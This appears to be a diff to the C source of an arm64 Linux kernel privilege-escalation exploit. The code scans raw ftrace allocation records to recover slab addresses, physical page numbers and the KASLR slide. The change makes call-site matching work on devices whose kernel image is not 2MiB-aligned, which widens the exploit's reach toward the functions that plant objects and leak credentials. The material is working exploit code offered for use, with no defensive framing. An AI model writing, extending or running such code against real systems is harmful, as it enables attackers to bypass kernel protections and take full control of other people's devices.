@@ -1243,6 +1243,7 @@ static int is_kernel_ptr(unsigned long long v)
  */
 static int pair_slab_pfn(const unsigned char *b, size_t n, int pid,
                          unsigned long long vslab,
+                         unsigned long long timer_site,
                          unsigned long long *out_pfn)
 {
     unsigned long long pend[64];
@@ -1264,7 +1265,7 @@ static int pair_slab_pfn(const unsigned char *b, size_t n, int pid,
             }
             continue;
         }
-        if ((u64(b, i) & 0x1fffffULL) != TIMER_SITE_LOW21 ||
+        if (u64(b, i) != timer_site ||
             u64(b, i + ALLOC_REQ_OFF) != TIMER_ALLOC ||
             u64(b, i + ALLOC_REQ_OFF + 8) != TIMER_ALLOC)
             continue;
@@ -1286,47 +1287,94 @@ static int pair_slab_pfn(const unsigned char *b, size_t n, int pid,
 
 /*
  * Raw ftrace field layout (per-boot ids have no readable metadata):
- *   kmem_cache_alloc: [i-4] pid, [i] site, [i+8] ptr, [i+16] req, [i+24] alloc
+ *   kmem_cache_alloc: [i-4] pid, [i] site, [i+8] ptr,
+ *                     [i+ALLOC_REQ_OFF] req, [i+ALLOC_REQ_OFF+8] alloc
  *   mm_page_alloc/free: [i-8] type, [i-4] pid, [i] pfn, [i+8] order
  */
 static int scan_timer_allocs(const unsigned char *b, size_t n, int pid,
                              unsigned long long *out, int max,
                              unsigned long long *first_site)
 {
-    int cnt = 0;
+    enum { MAXS = 64 };
+    unsigned long long sites[MAXS];
+    int counts[MAXS];
+    int ns = 0, cnt = 0, best = 0;
+    unsigned long long chosen = 0;
 
+    /*
+     * The timer call_site is the runtime address of the instruction after
+     * kmem_cache_alloc(posix_timers_cache) in do_timer_create.  On arm64
+     * Linux 6.18 the low 21 bits of the KASLR slide are taken from the
+     * physical placement of the image (pa_base % 2MiB), so they are not
+     * necessarily zero: a device whose bootloader loaded the Image at a
+     * non-2MiB-aligned physical address has a runtime call_site that does
+     * NOT share the profile's static low21 bits.  Identify the call_site by
+     * its 0x180-byte slab geometry and keep the one that dominates this
+     * pid's allocations; a static-low21 match wins ties, preserving the
+     * historical behaviour on 2MiB-aligned boots.
+     */
     for (size_t i = 8; i + 40 <= n; i += 4)
     {
         unsigned long long site, ptr;
+        int k;
 
         if (u32(b, i - 4) != (unsigned)pid)
             continue;
         site = u64(b, i);
-        if ((site & 0x1fffffULL) != TIMER_SITE_LOW21)
-            continue;
         ptr = u64(b, i + 8);
-        if (u64(b, i + ALLOC_REQ_OFF) != TIMER_ALLOC ||
-            u64(b, i + ALLOC_REQ_OFF + 8) != TIMER_ALLOC ||
-            !is_kernel_ptr(ptr))
+        if (!is_kernel_ptr(site) || !is_kernel_ptr(ptr) ||
+            u64(b, i + ALLOC_REQ_OFF) != TIMER_ALLOC ||
+            u64(b, i + ALLOC_REQ_OFF + 8) != TIMER_ALLOC)
             continue;
-        if (!cnt && first_site)
-            *first_site = site;
-        if (cnt < max)
-            out[cnt++] = ptr;
+        for (k = 0; k < ns; k++)
+            if (sites[k] == site)
+                break;
+        if (k == ns)
+        {
+            if (ns >= MAXS)
+                continue;
+            sites[ns] = site;
+            counts[ns] = 0;
+            ns++;
+        }
+        counts[k]++;
     }
+    for (int k = 0; k < ns; k++)
+    {
+        if (counts[k] > best || !chosen ||
+            (counts[k] == best &&
+             (sites[k] & 0x1fffffULL) == TIMER_SITE_LOW21 &&
+             (chosen & 0x1fffffULL) != TIMER_SITE_LOW21))
+        {
+            best = counts[k];
+            chosen = sites[k];
+        }
+    }
+    if (!chosen)
+        return 0;
+    for (size_t i = 8; i + 40 <= n; i += 4)
+    {
+        if (u32(b, i - 4) != (unsigned)pid)
+            continue;
+        if (u64(b, i) != chosen || !is_kernel_ptr(u64(b, i + 8)) ||
+            u64(b, i + ALLOC_REQ_OFF) != TIMER_ALLOC ||
+            u64(b, i + ALLOC_REQ_OFF + 8) != TIMER_ALLOC)
+            continue;
+        if (cnt < max)
+            out[cnt++] = u64(b, i + 8);
+    }
+    if (first_site)
+        *first_site = chosen;
     return cnt;
 }
 
 /*
  * What a failed timer scan actually saw.
  *
- * scan_timer_allocs() rejects every record whose call_site low21 differs from
- * the profile.  That is the right call for the exploit itself, because the
- * same value is the slide anchor, but it leaves a device with the right slab
- * geometry and a different kernel text with nothing but `site=0 count=0`.
- * This second pass drops the site filter so the log can tell the three cases
- * apart: the event never recorded, the object size is different, or the
- * profile call site is wrong (and then which call sites the kernel did use).
+ * This diagnostics pass groups every kmem_cache_alloc record of the pid by
+ * call_site so a log can tell the three cases apart: the event never
+ * recorded, the object size is different, or the kernel text differs from
+ * the profile (and then which call sites the kernel did use).
  */
 static void explain_timer_scan(const unsigned char *b, size_t n, int pid)
 {
@@ -1384,9 +1432,9 @@ static void explain_timer_scan(const unsigned char *b, size_t n, int pid)
         return;
     }
     logf("[-] %d of %d kmem_cache_alloc records are %#llx-byte slab "
-         "allocations, but no call_site has low21 %#llx (conf timer_site="
-         "%#llx)\n", sized, total, (unsigned long long)TIMER_ALLOC,
-         TIMER_SITE_LOW21, STATIC_TIMER_SITE);
+         "allocations, but no usable timer call_site was selected "
+         "(conf timer_site=%#llx)\n", sized, total,
+         (unsigned long long)TIMER_ALLOC, STATIC_TIMER_SITE);
     for (int k = 0; k < nk && k < 4; k++)
     {
         int best = -1;
@@ -1434,9 +1482,12 @@ static int scan_cred_allocs(const unsigned char *b, size_t n, int pid,
 }
 
 static int scan_task_allocs(const unsigned char *b, size_t n, int pid,
+                            unsigned long long slide_low21,
                             unsigned long long *out)
 {
     int found = 0;
+    unsigned long long task_site_low21 =
+        (COPY_PROCESS_LOW21 + slide_low21) & 0x1fffffULL;
 
     for (size_t i = 8; i + 40 <= n; i += 4)
     {
@@ -1445,7 +1496,7 @@ static int scan_task_allocs(const unsigned char *b, size_t n, int pid,
         if (u32(b, i - 4) != (unsigned)pid)
             continue;
         site = u64(b, i);
-        if ((site & 0x1fffffULL) != COPY_PROCESS_LOW21)
+        if ((site & 0x1fffffULL) != task_site_low21)
             continue;
         ptr = u64(b, i + 8);
         req = u64(b, i + ALLOC_REQ_OFF);
@@ -3225,7 +3276,7 @@ static void run_plant(unsigned long long target, int tag, int mode,
     {
         unsigned long long bpfn = 0;
 
-        if (pair_slab_pfn(raw, (size_t)n, etid, vslab, &bpfn))
+        if (pair_slab_pfn(raw, (size_t)n, etid, vslab, site0, &bpfn))
         {
             logf("[+] plant%d pair pfn=%#llx base_vote=%#llx pair_base=%#llx "
                  "agree=%d\n", tag, bpfn, g_base,
@@ -3657,7 +3708,7 @@ static void run_probe(unsigned char *raw)
                  "mod264=%llu mod256=%llu\n", V, V & SLAB_OFF_MASK,
                  (V & SLAB_OFF_MASK) + TIMER_NODE_OFF, (V & SLAB_OFF_MASK) + TIMER_NODE_OFF + 0x18,
                  (V & SLAB_OFF_MASK) % 264, (V & SLAB_OFF_MASK) % 256);
-            if (pair_slab_pfn(raw, (size_t)n, etid, vslab, &pfn))
+            if (pair_slab_pfn(raw, (size_t)n, etid, vslab, site0, &pfn))
                 logf("[probe] pair pfn=%#llx pair_base=%#llx agree=%d\n",
                      pfn, vslab - (pfn << PAGE_SHIFT),
                      (vslab - (pfn << PAGE_SHIFT)) == base);
@@ -3757,7 +3808,8 @@ static unsigned long long leak_cred(unsigned char *raw,
         if (n > 0)
         {
             c = scan_cred_allocs(raw, (size_t)n, (int)p, &site, &R);
-            tc = scan_task_allocs(raw, (size_t)n, getpid(), &task);
+            tc = scan_task_allocs(raw, (size_t)n, getpid(),
+                                  g_slide & 0x1fffffULL, &task);
         }
         if (R && (!g_fake_stage || task))
         {
